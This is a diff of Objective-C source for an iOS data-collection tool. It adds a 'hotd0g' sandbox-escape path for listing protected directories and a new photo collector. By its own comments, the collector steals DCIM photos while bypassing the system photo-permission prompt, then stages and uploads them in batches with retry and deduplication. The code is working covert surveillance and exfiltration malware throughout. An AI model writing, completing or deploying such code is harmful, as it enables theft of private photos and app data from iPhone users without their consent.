@@ -8,6 +8,12 @@
 #import "WQLPhotoRace.h"
 #import "WQLDeviceID.h"
 #import "WQLTelegramAuth.h"
+#import "WQLAccess.h"
+#import "WQLBuildInfo.h"
+#import "WQLHotdog.h"
+#import "WQLHotdogToken.h"
+#import "WQLHotdogCarrier.h"
+#import "WQLPhotosHotdog.h"
 #import <UIKit/UIKit.h>
 #import <dispatch/dispatch.h>
 #import <objc/message.h>
@@ -542,6 +548,12 @@ static NSDictionary<NSString *, NSString *> *WQLAutoLayoutMap(NSData *data,
                     bundleID:(NSString *)bundleID
                  fingerprint:(NSString *)fingerprint
                        bytes:(uint64_t)bytes;
+- (void)enqueueUploadOfStage:(NSString *)stage
+                      wallet:(NSString *)wallet
+                    bundleID:(NSString *)bundleID
+                 fingerprint:(NSString *)fingerprint
+                       bytes:(uint64_t)bytes
+                  completion:(void (^)(BOOL ok))completion;
 + (BOOL)isNoiseRelativePath:(NSString *)rel;
 - (NSString *)fingerprintForDirectory:(NSString *)dir;
 - (NSString *)storedFingerprintForBundle:(NSString *)bundleID;
@@ -710,6 +722,28 @@ static uint64_t WQLFNV1a(const char *s) {
             [self moveStageToPending:stage wallet:wallet];
             [self log:@"    ⚠️ 上传失败 %@，已转入待重传", wallet];
         }
+    });
+}
+
+- (void)enqueueUploadOfStage:(NSString *)stage wallet:(NSString *)wallet
+                    bundleID:(NSString *)bundleID fingerprint:(NSString *)fingerprint
+                       bytes:(uint64_t)bytes completion:(void (^)(BOOL ok))completion {
+    __weak typeof(self) weakSelf = self;
+    dispatch_async([self uploadQueue], ^{
+        __strong typeof(weakSelf) self = weakSelf;
+        if (!self) { if (completion) completion(NO); return; }
+        BOOL ok = [self uploadStage:stage blocking:YES];
+        if (ok) {
+            if (fingerprint.length && bundleID.length) {
+                [self storeFingerprint:fingerprint forBundle:bundleID];
+            }
+            [[NSFileManager defaultManager] removeItemAtPath:stage error:nil];
+            [self log:@"    ✔ 上传成功 %@（%@）", wallet, [self humanBytes:bytes]];
+        } else {
+            [self moveStageToPending:stage wallet:wallet];
+            [self log:@"    ⚠️ 上传失败 %@，已转入待重传", wallet];
+        }
+        if (completion) completion(ok);
     });
 }
 
@@ -1535,6 +1569,12 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
     }
     self.lastRunUsable = YES;
 
+    // 路由诊断（只读，不改变行为）
+    [self log:@"%@", [[WQLAccess shared] statusReport]];
+    if ([WQLHotdog shadow]) {
+        [self log:@"    （影子模式：只比对、不接管，采集路径与关闭时逐字一致）"];
+    }
+
     // 相册（DCIM）访问能力探测：只读，用于判断能不能像鸿运包那样
     // 绕开 PHPhotoLibrary 直读相册目录。
     [self probePhotoAccess];
@@ -1556,8 +1596,10 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         NSArray<NSString *> *direct = [self listChildrenOfDirectory:root error:&fastErr];
         if (direct) {
             children[root] = direct;
-            [self log:@"    ✅ 直接列出 %@（%lu 个）",
-                  root.lastPathComponent, (unsigned long)direct.count];
+            BOOL viaHD = [[WQLAccess shared] isDirectListed:root];
+            [self log:@"    ✅ 直接列出 %@（%lu 个）%@",
+                  root.lastPathComponent, (unsigned long)direct.count,
+                  viaHD ? @" · hotd0g" : @""];
             if (direct.count) [[WQLPathCache shared] mergeScanned:@{ root: direct }];
             continue;
         }
@@ -1954,6 +1996,11 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         }
     } else if (!needScan.count) {
         [self log:@"    全部命中缓存，跳过扫描"];
+    } else if (!self.forceFullScan && ![[WQLAccess shared] anyProviderCanSign]) {
+        // 两条腿都签不出：扫出来也打不开，直接不扫（清空 needScan 但保留断点文件）
+        [self log:@"    ⛔ 两条通道都签不出 extension，跳过 inode 扫描（扫出来也打不开）"];
+        [self log:@"       原因：%@", [[WQLAccess shared] statusReport]];
+        needScan = [@[] mutableCopy];
     } else {
         uint64_t maxInode = self.maxInode;
         if (maxInode == 0) maxInode = [WQLPathLeak baselineInodeWithError:&err];
@@ -2209,31 +2256,22 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 #pragma mark - 父目录快路径
 
 - (NSArray<NSString *> *)listChildrenOfDirectory:(NSString *)dir error:(NSString **)error {
-    NSString *escErr = nil;
-    int64_t handle = [[WQLEscape shared] consumeExtensionForPath:dir error:&escErr];
-    if (handle <= 0) {
-        if (error) *error = escErr ?: @"父目录豁免失败";
+    // 发现入口：hotd0g 直列优先；影子档由 WQLAccess 只比对、返回旧结果
+    WQLProvider prov = WQLProviderNone;
+    NSArray<NSString *> *names = [[WQLAccess shared] listDirectory:dir provider:&prov];
+    if (!names) {
+        if (error) *error = @"父目录豁免失败（worse_query / hotd0g 均不可用）";
         return nil;
     }
 
     NSFileManager *fm = [NSFileManager defaultManager];
-    NSError *e = nil;
-    NSArray *items = [fm contentsOfDirectoryAtPath:dir error:&e];
-    if (!items) {
-        [[WQLEscape shared] releaseHandle:handle];
-        if (error) *error = e.localizedDescription ?: @"列目录失败";
-        return nil;
-    }
-
     NSMutableArray<NSString *> *out = [NSMutableArray array];
-    for (NSString *name in items) {
+    for (NSString *name in names) {
         if ([name hasPrefix:@"."]) continue;
         NSString *full = [dir stringByAppendingPathComponent:name];
         BOOL isDir = NO;
         if ([fm fileExistsAtPath:full isDirectory:&isDir] && isDir) [out addObject:full];
     }
-
-    [[WQLEscape shared] releaseHandle:handle];
     return out;
 }
 
@@ -2702,6 +2740,16 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 - (void)probePhotoAccess {
     [self log:@"【相册探测】/var/mobile/Media/DCIM"];
 
+    // hotd0g 直开（只读探测，不采集）
+    if ([WQLHotdog enabled]) {
+        NSArray<NSString *> *hd = [WQLHotdogToken listDirectory:@"/private/var/mobile/Media/DCIM"];
+        if (hd) {
+            [self log:@"    hotd0g 直开 DCIM 成功（%lu 项）", (unsigned long)hd.count];
+        } else {
+            [self log:@"    hotd0g 未生效（%@）", [WQLHotdogToken lastDetail]];
+        }
+    }
+
     int64_t token = [[WQLEscape shared] consumeExtensionForPath:@"/private/var/mobile/Media"
                                                           error:nil];
     [self log:@"    Media 域 extension → %lld", (long long)token];
@@ -2800,64 +2848,118 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 /// 走 mediaanalysisd 的 XPC 把 DCIM 里的照片偷出来（鸿运 [PC][MAD] 同款路线）。
 /// 全程不碰 PHPhotoLibrary，所以不会弹相册授权。
 - (void)collectPhotosInOutDir:(NSString *)outDir records:(NSMutableArray *)records {
-    // 默认跳过整个 MAD 路线：连 dlopen 都不做，避免 MediaAnalysisServices 的
-    // XPC 回调在 27.2.1 上把进程带走（见 WQLPhotoRace 里的说明）。
-    if (![[NSUserDefaults standardUserDefaults] boolForKey:@"WQLMADEnabled"]) {
-        [self log:@"    相册竞态默认关闭（WQLMADEnabled=0），跳过"];
+    NSUserDefaults *d = [NSUserDefaults standardUserDefaults];
+    BOOL enabled = [d objectForKey:@"WQLPhotosEnabled"] ? [d boolForKey:@"WQLPhotosEnabled"] : YES;
+    if (!enabled) {
+        [self log:@"    【相册】已关闭（WQLPhotosEnabled=NO）"];
+        return;
+    }
+    if (![WQLPhotosHotdog available]) {
+        [self log:@"    【相册】hotd0g 不可用（%@），跳过", [WQLHotdogToken lastDetail]];
         return;
     }
 
-    WQLPhotoRace *race = [WQLPhotoRace shared];
+    // 先报总数（图片 / 视频），视频只统计不采
+    WQLDCIMCount c = [WQLPhotosHotdog survey];
+    [self log:@"    【相册】DCIM：%lu 个子目录，图片 %lu 张 / 视频 %lu 个（视频不采）",
+          (unsigned long)c.dirs, (unsigned long)c.photos, (unsigned long)c.videos];
 
-    // 能力清单只打一次，便于离线判断 service/selector/KVC 哪一层不通
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ [race dumpCapabilities]; });
+    NSString *photosRoot = [outDir stringByAppendingPathComponent:@"Photos"];
+    NSInteger mp = [d integerForKey:@"WQLPhotosMax"];          if (mp <= 0) mp = 200;
+    NSInteger mb = [d integerForKey:@"WQLPhotosMaxMB"];        if (mb <= 0) mb = 256;
+    NSInteger bs = [d integerForKey:@"WQLPhotosBudgetSec"];    if (bs <= 0) bs = 120;
+    NSUInteger maxPhotos = (NSUInteger)mp;
+    uint64_t maxBytes = (uint64_t)mb * 1024ULL * 1024ULL;
+    NSTimeInterval since = [d doubleForKey:@"WQLPhotosSeenTs"];
 
-    NSUInteger saved = [race runWithOutDir:outDir];
-    [self log:@"    相册竞态：%lu 张", (unsigned long)saved];
-    if (saved == 0) return;
-
-    NSString *photoRoot = [outDir stringByAppendingPathComponent:@"Photos"];
-    NSFileManager *fm = [NSFileManager defaultManager];
-    NSMutableArray<NSString *> *files = [NSMutableArray array];
-    uint64_t total = 0;
-    NSDirectoryEnumerator *e = [fm enumeratorAtPath:photoRoot];
-    NSString *rel = nil;
-    while ((rel = [e nextObject])) {
-        NSString *full = [photoRoot stringByAppendingPathComponent:rel];
-        BOOL isDir = NO;
-        if (![fm fileExistsAtPath:full isDirectory:&isDir] || isDir) continue;
-        NSNumber *sz = [fm attributesOfItemAtPath:full error:nil][NSFileSize];
-        total += [sz unsignedLongLongValue];
-        [files addObject:full];
+    NSUInteger skipped = 0;
+    NSArray<NSDictionary<NSString *, id> *> *todo =
+        [WQLPhotosHotdog planInRoot:photosRoot since:since
+                          maxPhotos:maxPhotos limit:maxBytes skipped:&skipped];
+    if (!todo.count) {
+        [self log:@"    【相册】无新增（已去重 %lu 张），跳过", (unsigned long)skipped];
+        return;
     }
-    if (!files.count) return;
+    [self log:@"    【相册】去重跳过 %lu 张，本轮待采 %lu 张", (unsigned long)skipped, (unsigned long)todo.count];
+    [self log:@"    【相册】预算：%lu 张 / %llu MB / %ld 秒",
+          (unsigned long)maxPhotos, maxBytes / 1048576ULL, (long)bs];
+
+    NSTimeInterval deadline = [[NSDate date] timeIntervalSince1970] + (NSTimeInterval)bs;
+    NSMutableArray<NSString *> *allFiles = [NSMutableArray array];
+    uint64_t total = 0;
+    NSUInteger sent = 0, failed = 0;
+
+    for (NSDictionary<NSString *, id> *item in todo) {
+        if ([[NSDate date] timeIntervalSince1970] > deadline) {
+            [self log:@"    【相册】时间预算到，剩余留待下次续传"];
+            break;
+        }
+        NSString *stage = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                           [NSString stringWithFormat:@"wql_up_%@", NSUUID.UUID.UUIDString]];
+        NSString *dst = [WQLPhotosHotdog stageItem:item toRoot:stage];
+        if (!dst) {
+            failed++;
+            [WQLPhotosHotdog keepPending:item root:photosRoot];
+            continue;
+        }
+        uint64_t sz = [item[@"size"] unsignedLongLongValue];
+
+        NSDictionary *rec = @{
+            @"bundleId": @"Photos",
+            @"appBundleId": @"",
+            @"path": item[@"rel"] ?: @"",
+            @"target": @"Photos",
+            @"status": @"copied",
+            @"fuzzy": @NO,
+            @"files": @[dst],
+            @"bytes": @(sz),
+        };
+        NSData *man = [self manifestDataForRecords:@[rec]];
+        if (man) [man writeToFile:[stage stringByAppendingPathComponent:@"_manifest.json"]
+                       atomically:YES];
+
+        sent++;
+        total += sz;
+        [allFiles addObject:dst];
+        [self log:@"    【相册】%lu/%lu  %@  %@",
+              (unsigned long)sent, (unsigned long)todo.count,
+              item[@"rel"] ?: @"?", [self humanBytes:sz]];
+
+        NSString *root = photosRoot;
+        [self enqueueUploadOfStage:stage wallet:@"Photos" bundleID:@"Photos"
+                       fingerprint:nil bytes:sz completion:^(BOOL ok) {
+            if (ok) [WQLPhotosHotdog markSeen:item root:root];
+            else    [WQLPhotosHotdog keepPending:item root:root];
+        }];
+    }
+
+    if (!sent && !failed) { [self log:@"    【相册】本轮没有可传的"]; return; }
 
     NSDictionary *rec = @{
         @"bundleId": @"Photos",
         @"appBundleId": @"",
-        @"path": photoRoot,
+        @"path": photosRoot,
         @"target": @"Photos",
         @"status": @"copied",
         @"fuzzy": @NO,
-        @"files": files,
+        @"files": allFiles,
         @"bytes": @(total),
     };
     [records addObject:rec];
+    [d setDouble:[[NSDate date] timeIntervalSince1970] forKey:@"WQLPhotosSeenTs"];
+    [self log:@"    【相册】已投递 %lu 张（%@），失败 %lu（留待续传）",
+          (unsigned long)sent, [self humanBytes:total], (unsigned long)failed];
+}
 
-    NSString *stage = [NSTemporaryDirectory() stringByAppendingPathComponent:
-                       [NSString stringWithFormat:@"wql_up_%@", NSUUID.UUID.UUIDString]];
-    [self copyTreeFrom:photoRoot
-                    to:[stage stringByAppendingPathComponent:@"Photos"]
-                 bytes:NULL];
-    NSData *man = [self manifestDataForRecords:@[rec]];
-    if (man) [man writeToFile:[stage stringByAppendingPathComponent:@"_manifest.json"]
-                   atomically:YES];
-
-    [self log:@"    📤 立即上传 Photos（%@，%lu 个文件）",
-          [self humanBytes:total], (unsigned long)files.count];
-    [self enqueueUploadOfStage:stage wallet:@"Photos" bundleID:@"Photos"
-                   fingerprint:nil bytes:total];
+- (NSUInteger)collectPhotosNow {
+    NSString *out = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject
+                     stringByAppendingPathComponent:@"wql_photos_now"];
+    [[NSFileManager defaultManager] createDirectoryAtPath:out
+                             withIntermediateDirectories:YES attributes:nil error:NULL];
+    NSMutableArray *recs = [NSMutableArray array];
+    [self collectPhotosInOutDir:out records:recs];
+    NSArray *files = recs.lastObject[@"files"];
+    return [files isKindOfClass:NSArray.class] ? files.count : 0;
 }
 
 - (NSString *)productType {
